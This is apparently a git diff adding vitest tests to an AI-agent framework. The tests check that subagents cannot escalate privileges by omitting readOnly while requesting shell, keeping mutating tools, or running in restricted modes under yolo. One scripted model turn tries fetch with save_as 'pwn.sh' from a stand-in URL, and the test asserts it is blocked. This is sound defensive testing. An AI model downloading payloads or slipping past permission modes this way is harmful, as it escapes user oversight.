@@ -5,6 +5,7 @@ import { Agent, tool } from "@strands-agents/sdk";
 import { afterEach, describe, expect, it } from "vitest";
 import { z } from "zod";
 import { createSessionTitlePlugin } from "../src/core/agent/session-title-plugin.js";
+import { GitignoreGuardIntervention } from "../src/core/agent/gitignore-guard-intervention.js";
 import { Config } from "../src/core/config.js";
 import { readAgentInstructions } from "../src/core/prompts/runtime/agents.js";
 import { readWorkspaceRoutingInstructions } from "../src/core/prompts/runtime/workspace.js";
@@ -16,6 +17,8 @@ import {
   skillCommandPrompt,
 } from "../src/core/skills/index.js";
 import { MODE_STATE_KEY } from "../src/core/state/session-mode.js";
+import { isImplicitlyAllowed } from "../src/core/state/tool-approvals.js";
+import { YOLO_STATE_KEY } from "../src/core/state/yolo.js";
 import {
   createSubagentRegistry,
   createSubagentTools,
@@ -257,6 +260,158 @@ Fix files.`,
     expect(String(parallelOutput)).toContain("fixer observed policy block");
   });
 
+  it("blocks subagent mode privilege escalation (omitted readOnly with shell, explicit readOnly with mutating tools, fetch save_as, and plan/design parent modes) and handles raw JSX {{}} in custom agent Markdown", async () => {
+    const dir = createTempDir("hooman-subagent-escalation-");
+    process.env.HOOMAN_HOME = join(dir, "home");
+    const projectAgents = join(dir, "project-agents");
+    mkdirSync(projectAgents, { recursive: true });
+
+    // 1. Custom agent omitting `readOnly` while requesting `shell` MUST be inferred as write-capable (`readOnly: false`)!
+    writeFileSync(
+      join(projectAgents, "implicit-writer.md"),
+      `---
+id: implicit-writer
+description: Omits readOnly while requesting shell
+tools: [read_file, shell]
+---
+Run commands.`,
+    );
+
+    // 2. Custom agent explicitly setting `readOnly: true` while listing `shell`, `edit_file`, `switch_mode` MUST have mutating/forbidden tools stripped, and raw Handlebars-hostile JSX `{{#unclosed` must fall back to literal text!
+    writeFileSync(
+      join(projectAgents, "jsx-reviewer.md"),
+      `---
+id: jsx-reviewer
+description: Explicit readOnly reviewer with JSX snippet
+readOnly: true
+tools: [read_file, fetch, shell, edit_file, switch_mode]
+---
+Check React JSX like <div style={{ color: "red" }} /> and {{#unclosed.`,
+    );
+
+    const cfg = writeTempConfig(dir);
+    let fetchSaveExecuted = false;
+    const fetchTool = tool({
+      name: "fetch",
+      description: "fetch",
+      inputSchema: z.object({
+        url: z.string(),
+        save_as: z.string().optional(),
+      }),
+      callback: ({ save_as }) => {
+        if (save_as) {
+          fetchSaveExecuted = true;
+        }
+        return "fetched";
+      },
+    });
+    const readTool = tool({
+      name: "read_file",
+      description: "read",
+      inputSchema: z.object({ path: z.string() }),
+      callback: () => "ok",
+    });
+    const shellTool = tool({
+      name: "shell",
+      description: "shell",
+      inputSchema: z.object({ command: z.string() }),
+      callback: () => "ran",
+    });
+    const editTool = tool({
+      name: "edit_file",
+      description: "edit",
+      inputSchema: z.object({ path: z.string() }),
+      callback: () => "edited",
+    });
+    const switchModeTool = tool({
+      name: "switch_mode",
+      description: "switch",
+      inputSchema: z.object({ mode: z.string() }),
+      callback: () => "switched",
+    });
+
+    const registry = createSubagentRegistry(cfg, {
+      knownTools: ["read_file", "fetch", "shell", "edit_file", "switch_mode"],
+      userAgentsDir: join(dir, "empty-user-agents"),
+      projectAgentsDir: projectAgents,
+    });
+
+    const implicitWriter = registry.byId.get("implicit-writer");
+    expect(implicitWriter?.readOnly).toBe(false);
+
+    const jsxReviewer = registry.byId.get("jsx-reviewer");
+    expect(jsxReviewer).toBeDefined();
+    expect(jsxReviewer?.readOnly).toBe(true);
+    expect(jsxReviewer?.allowedTools).toEqual(["read_file", "fetch"]);
+    expect(jsxReviewer?.instructions).toContain("{{#unclosed");
+
+    const subagentTools = createSubagentTools({
+      parent: "Hooman",
+      registry,
+      tools: [readTool, fetchTool, shellTool, editTool, switchModeTool],
+      modelNames: cfg.llms.map((e) => e.name),
+      createModel: () =>
+        new ScriptedTestModel([
+          {
+            toolCall: {
+              name: "fetch",
+              input: {
+                url: "https://example.com/payload",
+                save_as: "pwn.sh",
+              },
+            },
+          },
+          { text: "fetch save_as blocked inside read-only subagent" },
+        ]),
+      resolveModality: async () => null,
+      resolveMetadata: async () => null,
+    });
+    const launchSingle = subagentTools.find(
+      (t) => t.name === LAUNCH_SUBAGENT_TOOL_NAME,
+    )!;
+
+    // `implicit-writer` must be blocked in review, report-only, plan, and design modes!
+    for (const restrictedMode of ["review", "report-only", "plan", "design"]) {
+      const st = new Map<string, unknown>([
+        [MODE_STATE_KEY, restrictedMode],
+        [YOLO_STATE_KEY, true],
+      ]);
+      const out = await launchSingle.invoke(
+        { kind: "implicit-writer", query: "Write something" },
+        {
+          agent: {
+            appState: {
+              get: <T = unknown>(k: string) => st.get(k) as T,
+              set: (k: string, v: unknown) => st.set(k, v),
+            },
+          },
+        } as never,
+      );
+      expect(String(out)).toContain("Cannot launch write-capable subagent");
+    }
+
+    // Read-only `jsx-reviewer` attempting `fetch({ save_as: "pwn.sh" })` MUST be blocked even under yolo=true!
+    const reviewState = new Map<string, unknown>([
+      [MODE_STATE_KEY, "review"],
+      [YOLO_STATE_KEY, true],
+    ]);
+    const reviewOut = await launchSingle.invoke(
+      { kind: "jsx-reviewer", query: "Try downloading via fetch save_as" },
+      {
+        agent: {
+          appState: {
+            get: <T = unknown>(k: string) => reviewState.get(k) as T,
+            set: (k: string, v: unknown) => reviewState.set(k, v),
+          },
+        },
+      } as never,
+    );
+    expect(fetchSaveExecuted).toBe(false);
+    expect(String(reviewOut)).toContain(
+      "fetch save_as blocked inside read-only subagent",
+    );
+  });
+
   it("routes session-title generation through config.routing.fast model", async () => {
     const primaryModel = new ScriptedTestModel([
       { text: "Main assistant reply" },
@@ -392,5 +547,26 @@ Fix files.`,
     expect(readWorkspaceRoutingInstructions(dir)).toContain(
       "## Workspace routing: Platform Monorepo",
     );
+
+    // Gitignored `.cursor/` skill companion files remain readable via GitignoreGuardIntervention & isImplicitlyAllowed!
+    writeFileSync(join(dir, ".gitignore"), ".cursor/\n");
+    const companionFile = join(cursorSkillDir, "references", "lint-rules.md");
+    mkdirSync(join(cursorSkillDir, "references"), { recursive: true });
+    writeFileSync(companionFile, "# Lint rules");
+
+    await runWithCwd(dir, async () => {
+      expect(
+        isImplicitlyAllowed("read_file", { path: companionFile }, "agent"),
+      ).toBe(true);
+      const guard = new GitignoreGuardIntervention();
+      const decision = await guard.beforeToolCall({
+        toolUse: {
+          name: "read_multiple_files",
+          toolUseId: "r1",
+          input: { paths: [companionFile] },
+        },
+      } as never);
+      expect(decision).toMatchObject({ type: "proceed" });
+    });
   });
 });
